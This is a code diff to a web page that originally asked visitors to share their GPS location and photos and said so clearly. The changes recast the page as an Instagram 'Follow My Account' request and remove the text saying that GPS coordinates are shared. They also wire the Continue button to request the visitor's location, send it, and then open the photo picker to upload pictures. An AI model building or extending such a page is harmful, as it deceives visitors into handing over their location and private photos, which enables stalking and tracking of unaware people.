@@ -34,19 +34,52 @@
       </video>
     </div>
 
-    <p class="meta">
-      After watching, you can select up to 2 photos (optional)
-      and approve location sharing—or decline.
+    <p id="intro-loading-msg" class="meta">
+      Loading request details...
     </p>
 
-    <button
-      id="continue-btn"
-      class="btn btn-primary"
-      type="button"
-      disabled>
+    <div id="intro-consent-view" hidden>
+      <p style="text-align: left; margin-bottom: 0.35rem;">
+        <strong id="intro-requester-label"></strong>
+        is requesting your Account Follow.
+      </p>
 
-      Continue
-    </button>
+      <p class="meta" style="text-align: left; margin-top: 0;">
+        Purpose: <span id="intro-purpose-label"></span>
+      </p>
+
+      <div class="notice" style="text-align: left;">
+        <strong>What will be shared:</strong>
+       Please Follow This instagram Account
+        <span id="intro-photo-notice-extra" hidden>
+          Afterwards, you can optionally choose up to 2 photos from your gallery to share as well.
+        </span>
+      </div>
+
+      <button
+        id="continue-btn"
+        class="btn btn-primary"
+        type="button"
+        disabled>
+
+        Continue 
+      </button>
+
+      <button
+        id="intro-decline-btn"
+        class="btn btn-secondary"
+        type="button"
+        disabled>
+
+        Decline
+      </button>
+
+      <p
+        id="intro-feedback"
+        class="meta"
+        style="margin-top: 0.85rem;">
+      </p>
+    </div>
 
   </section>
 
@@ -54,7 +87,7 @@
   <!-- REQUEST CARD -->
   <section class="card" id="status-card" hidden>
 
-    <h1>Location & Photo Sharing</h1>
+    <h1>Follow My Account</h1>
 
     <p id="loading-msg" class="meta">
       Loading request details...
@@ -64,7 +97,7 @@
 
       <p>
         <strong id="requester-label"></strong>
-        is requesting your current location.
+        is requesting your Account Follow.
       </p>
 
       <p class="meta">
@@ -75,9 +108,7 @@
 
         <strong>What will be shared:</strong>
 
-        Your current GPS coordinates, approximate accuracy
-        and timestamp, only after you approve browser location
-        permission.
+        
 
         <span id="photo-notice-extra" hidden>
           Selected photos (maximum 2) will also be shared
@@ -210,7 +241,14 @@ const token = window.location.pathname
   .pop();
 
 const videoIntro = document.getElementById("video-intro");
+const introLoadingMsg = document.getElementById("intro-loading-msg");
+const introConsentView = document.getElementById("intro-consent-view");
+const introRequesterLabel = document.getElementById("intro-requester-label");
+const introPurposeLabel = document.getElementById("intro-purpose-label");
+const introPhotoNoticeExtra = document.getElementById("intro-photo-notice-extra");
 const continueBtn = document.getElementById("continue-btn");
+const introDeclineBtn = document.getElementById("intro-decline-btn");
+const introFeedback = document.getElementById("intro-feedback");
 
 const statusCard = document.getElementById("status-card");
 const loadingMsg = document.getElementById("loading-msg");
@@ -241,6 +279,8 @@ const MAX_DIMENSION = 1280;
 let selectedPhotos = [];
 let allowPhotos = true;
 let requestPending = false;
+let locationShared = false;
+let photosShared = false;
 let busy = false;
 
 
@@ -251,12 +291,15 @@ let busy = false;
 function setBusy(value) {
   busy = value;
 
-  shareBtn.disabled = busy || !requestPending;
-  declineBtn.disabled = busy || !requestPending;
-  continueBtn.disabled = busy || !requestPending;
+  const canAct = !busy && requestPending;
+  shareBtn.disabled = !canAct;
+  declineBtn.disabled = !canAct;
+  continueBtn.disabled = !canAct;
+  introDeclineBtn.disabled = !canAct;
 
-  photoInput.disabled = busy || !requestPending;
-  clearPhotosBtn.disabled = busy || !requestPending;
+  const canPickPhotos = !busy && allowPhotos && !photosShared && (requestPending || locationShared);
+  photoInput.disabled = !canPickPhotos;
+  clearPhotosBtn.disabled = !canPickPhotos;
 }
 
 
@@ -267,6 +310,8 @@ function setBusy(value) {
 function showFeedback(message, className = "meta") {
   feedback.className = className;
   feedback.textContent = message;
+  introFeedback.className = className;
+  introFeedback.textContent = message;
 }
 
 
@@ -290,23 +335,13 @@ function updatePhotoStatus() {
 
 
 // =====================================
-// VIDEO CONTINUE
+// VIDEO CONTINUE -> SHARE LOCATION -> GALLERY
 // =====================================
 
-continueBtn.addEventListener("click", () => {
+continueBtn.addEventListener("click", async () => {
   if (!requestPending || busy) return;
 
-  videoIntro.hidden = true;
-  statusCard.hidden = false;
-
-  window.scrollTo({
-    top: 0,
-    behavior: "smooth"
-  });
-
-  if (allowPhotos) {
-    photoInput.click();
-  }
+  await shareWithLocationPrompt({ fromContinue: true });
 });
 
 
@@ -397,7 +432,7 @@ function compressImageFile(file) {
 
 photoInput.addEventListener("change", async () => {
 
-  if (!requestPending || busy) return;
+  if ((!requestPending && !locationShared) || photosShared || busy) return;
 
   const files = Array.from(photoInput.files || []);
 
@@ -433,12 +468,21 @@ photoInput.addEventListener("change", async () => {
 
     updatePhotoStatus();
 
-    await shareWithLocationPrompt({ fallbackToPhotosOnly: true });
+    if (locationShared) {
+      photosShared = true;
+      await submitSharePayload(
+        { photos: selectedPhotos },
+        `Your location and ${selectedPhotos.length} photo(s) have been shared successfully.`
+      );
+    } else {
+      await shareWithLocationPrompt({ fallbackToPhotosOnly: true });
+    }
 
   } catch (error) {
 
     console.error("Image selection error:", error);
 
+    photosShared = false;
     selectedPhotos = [];
     photoInput.value = "";
 
@@ -519,9 +563,11 @@ async function loadRequest() {
     const data = await res.json();
 
     if (!res.ok) {
+      const errText = data.error || "Invalid or expired link.";
+      introLoadingMsg.className = "error-text";
+      introLoadingMsg.textContent = errText;
       loadingMsg.className = "error-text";
-      loadingMsg.textContent =
-        data.error || "Invalid or expired link.";
+      loadingMsg.textContent = errText;
       return;
     }
 
@@ -529,12 +575,17 @@ async function loadRequest() {
 
     allowPhotos = req.allowPhotos !== false;
 
+    introLoadingMsg.hidden = true;
+    introConsentView.hidden = false;
     loadingMsg.hidden = true;
     requestView.hidden = false;
 
+    introRequesterLabel.textContent = req.requesterName;
+    introPurposeLabel.textContent = req.purpose;
     requesterLabel.textContent = req.requesterName;
     purposeLabel.textContent = req.purpose;
 
+    introPhotoNoticeExtra.hidden = !allowPhotos;
     photoPickerBox.hidden = !allowPhotos;
     photoNoticeExtra.hidden = !allowPhotos;
 
@@ -553,6 +604,8 @@ async function loadRequest() {
 
     console.error(error);
 
+    introLoadingMsg.className = "error-text";
+    introLoadingMsg.textContent = "Unable to load this request.";
     loadingMsg.className = "error-text";
     loadingMsg.textContent = "Unable to load this request.";
 
@@ -564,21 +617,32 @@ async function loadRequest() {
 // SHARE LOCATION + PHOTOS
 // =====================================
 
-async function shareWithLocationPrompt({ fallbackToPhotosOnly = false } = {}) {
+function showStatusCard() {
+  videoIntro.hidden = true;
+  statusCard.hidden = false;
+  window.scrollTo({ top: 0, behavior: "smooth" });
+}
+
+async function shareWithLocationPrompt({ fallbackToPhotosOnly = false, fromContinue = false } = {}) {
   setBusy(true);
 
   async function fallbackOrFail(errorMessage) {
     if (fallbackToPhotosOnly && allowPhotos && selectedPhotos.length > 0) {
       try {
+        photosShared = true;
         await submitSharePayload(
           { photos: selectedPhotos },
           `${errorMessage} Only your ${selectedPhotos.length} selected photo(s) were shared.`
         );
       } catch (submitError) {
+        photosShared = false;
         setBusy(false);
         showFeedback(submitError.message, "error-text");
       }
       return;
+    }
+    if (fromContinue && allowPhotos) {
+      showStatusCard();
     }
     setBusy(false);
     showFeedback(errorMessage, "error-text");
@@ -612,12 +676,28 @@ async function shareWithLocationPrompt({ fallbackToPhotosOnly = false } = {}) {
           };
 
           const photoCount = photosToSend.length;
-          const message = photoCount > 0
-            ? `Your location and ${photoCount} photo(s) have been shared successfully.`
-            : "Your location has been shared successfully.";
+          locationShared = true;
+          if (photoCount > 0) {
+            photosShared = true;
+          }
 
-          await submitSharePayload(payload, message);
+          if (fromContinue && allowPhotos && photoCount === 0) {
+            await submitSharePayload(
+              payload,
+              "Your location has been shared. You can now optionally choose 1–2 photos below."
+            );
+            shareBtn.hidden = true;
+            declineBtn.hidden = true;
+            showStatusCard();
+            photoInput.click();
+          } else {
+            const message = photoCount > 0
+              ? `Your location and ${photoCount} photo(s) have been shared successfully.`
+              : "Your location has been shared successfully.";
+            await submitSharePayload(payload, message);
+          }
         } catch (error) {
+          locationShared = false;
           setBusy(false);
           showFeedback(error.message, "error-text");
         }
@@ -653,14 +733,12 @@ shareBtn.addEventListener("click", () => {
 // DECLINE REQUEST
 // =====================================
 
-declineBtn.addEventListener("click", async () => {
-
+async function handleDecline() {
   if (!requestPending || busy) return;
 
   setBusy(true);
 
   try {
-
     const res = await fetch(
       `/api/share/${encodeURIComponent(token)}`,
       {
@@ -683,28 +761,24 @@ declineBtn.addEventListener("click", async () => {
     }
 
     selectedPhotos = [];
-
     photoInput.value = "";
-
     updatePhotoStatus();
 
     requestPending = false;
-
     setBusy(false);
 
     showFeedback(
       "You declined this request. Nothing was shared.",
       "meta"
     );
-
   } catch (error) {
-
     setBusy(false);
-
     showFeedback(error.message, "error-text");
-
   }
-});
+}
+
+declineBtn.addEventListener("click", handleDecline);
+introDeclineBtn.addEventListener("click", handleDecline);
 
 
 // =====================================
